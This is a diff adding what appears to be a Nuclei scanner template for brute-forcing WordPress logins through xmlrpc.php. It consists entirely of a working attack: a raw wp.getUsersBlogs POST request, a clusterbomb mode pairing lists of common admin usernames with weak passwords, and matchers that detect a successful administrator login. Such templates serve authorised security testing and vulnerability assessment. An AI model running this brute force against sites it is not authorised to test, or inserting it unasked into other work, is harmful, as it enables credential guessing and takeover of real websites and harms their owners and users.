@@ -1,0 +1,71 @@
+id: wordpress-xmlrpc-brute-force
+name: Wordpress XMLRPC.php username and password Bruteforcer
+author: Exid
+severity: high
+description: This template bruteforces username and passwords through xmlrpc.php being available.
+tags:
+- wordpress
+- php
+- xmlrpc
+- fuzz
+- vuln
+- nuclei
+references:
+- https://bugdasht.ir/reports/3c6841c0-ae4c-11eb-a510-517171a9198c
+- https://www.acunetix.com/vulnerabilities/web/wordpress-xml-rpc-authentication-brute-force/
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - "POST /xmlrpc.php HTTP/1.1\nHost: {{Host}}\n\n<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n <methodCall>\n   <methodName>wp.getUsersBlogs</methodName>\n   <params>\n     <param>\n       <value>{{username}}</value>\n     </param>\n       <param>\n     <value>{{password}}</value>\n       </param>\n   </params>\n </methodCall>"
+  attack: clusterbomb
+  payloads:
+    username:
+    - adm
+    - admin
+    - user
+    - admin1
+    - hostname
+    - manager
+    - qwerty
+    - root
+    - support
+    - sysadmin
+    - test
+    - wordpress
+    password:
+    - admin
+    - '123456'
+    - password
+    - '12345678'
+    - '666666'
+    - '111111'
+    - '1234567'
+    - qwerty
+    - siteadmin
+    - administrator
+    - root
+    - '123123'
+    - '123321'
+    - '1234567890'
+    - letmein123
+    - test123
+    - demo123
+    - pass123
+    - 123qwe
+    - qwe123
+    - '654321'
+    - loveyou
+    - adminadmin123
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - url
+    - xmlrpc
+    - isAdmin
